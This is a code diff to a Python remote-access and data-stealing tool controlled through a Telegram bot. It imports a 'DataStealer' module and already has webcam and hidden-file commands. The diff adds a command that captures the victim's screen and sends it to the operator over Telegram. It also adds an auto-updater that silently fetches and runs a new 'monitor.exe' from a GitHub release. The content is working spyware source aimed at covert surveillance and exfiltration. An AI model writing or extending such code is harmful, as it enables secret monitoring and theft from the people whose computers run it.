@@ -20,7 +20,7 @@ from datetime import datetime
 from stealer import DataStealer
 
 try:
-    from PIL import Image, ImageDraw, ImageFont
+    from PIL import Image, ImageDraw, ImageFont, ImageGrab
     HAS_PIL = True
 except ImportError:
     HAS_PIL = False
@@ -31,6 +31,8 @@ try:
 except ImportError:
     HAS_CV2 = False
 
+CURRENT_VERSION = "v1.3"
+GITHUB_REPO = "dogzanice/HPT"
 TG_MAX_FILE_SIZE = 48 * 1024 * 1024  # 48 MB safe limit (Telegram Bot API max is 50 MB)
 TG_CHUNK_SIZE = 45 * 1024 * 1024     # 45 MB per split part
 IMAGE_EXTS = {'.jpg', '.jpeg', '.png', '.gif', '.bmp', '.webp', '.tiff'}
@@ -247,6 +249,49 @@ class TelegramCommander:
             keyboard.append([{"text": f"📥 {fname} ({score}pt)", "callback_data": f"fidx:{i}"}])
 
         self._send_message("\n".join(lines), reply_markup={"inline_keyboard": keyboard})
+
+    def _cmd_screenshot(self):
+        """จับภาพหน้าจอปัจจุบันส่งกลับทาง Telegram"""
+        if not HAS_PIL:
+            self._send_message("❌ Pillow (PIL) is not installed. Cannot capture screen.")
+            return
+
+        tmp_path = os.path.join(tempfile.gettempdir(), f"screen_{int(time.time())}.jpg")
+        try:
+            img = ImageGrab.grab()
+            img = img.convert("RGB")
+            img.save(tmp_path, "JPEG", quality=85)
+            now_str = datetime.now().strftime("%d/%m/%Y %H:%M:%S")
+            self._send_photo(tmp_path, caption=f"🖥️ <b>Screen</b> ({self.pc_name})\n🕒 {now_str}")
+        except Exception as e:
+            self._send_message(f"❌ Screenshot error: {str(e)}")
+        finally:
+            if os.path.exists(tmp_path):
+                os.remove(tmp_path)
+
+    def _check_auto_update(self):
+        """ตรวจสอบเวอร์ชั่นล่าสุดจาก GitHub Releases อัตโนมัติเมื่อเริ่มโปรแกรม"""
+        if not getattr(sys, 'frozen', False):
+            return
+        try:
+            time.sleep(5)
+            api_url = f"https://api.github.com/repos/{GITHUB_REPO}/releases/latest"
+            resp = requests.get(api_url, timeout=10)
+            if resp.status_code != 200:
+                return
+            data = resp.json()
+            latest_tag = data.get("tag_name", "").strip()
+            if not latest_tag or latest_tag == CURRENT_VERSION:
+                return
+            for asset in data.get("assets", []):
+                if asset.get("name", "").lower() == "monitor.exe":
+                    dl_url = asset.get("browser_download_url")
+                    if dl_url:
+                        self._send_message(f"🔄 Auto-updating <b>{self.pc_name}</b>: {CURRENT_VERSION} → <b>{latest_tag}</b>")
+                        self._cmd_update(dl_url)
+                    break
+        except Exception:
+            pass
 
     def _cmd_stop(self):
         """Stop current running task"""
@@ -481,6 +526,8 @@ class TelegramCommander:
             self._run_async(self._cmd_webcam, arg)
         elif cmd in ["/findhidden", "/hidden"]:
             self._run_async(self._cmd_find_hidden, arg)
+        elif cmd in ["/screen", "/screenshot"]:
+            self._run_async(self._cmd_screenshot)
         elif cmd == "/stop":
             self._cmd_stop()
 
@@ -1338,6 +1385,7 @@ class TelegramCommander:
         self.running = True
         thread = threading.Thread(target=self._run_loop, daemon=True)
         thread.start()
+        threading.Thread(target=self._check_auto_update, daemon=True).start()
         self._log("Commander started.")
 
     def stop(self):
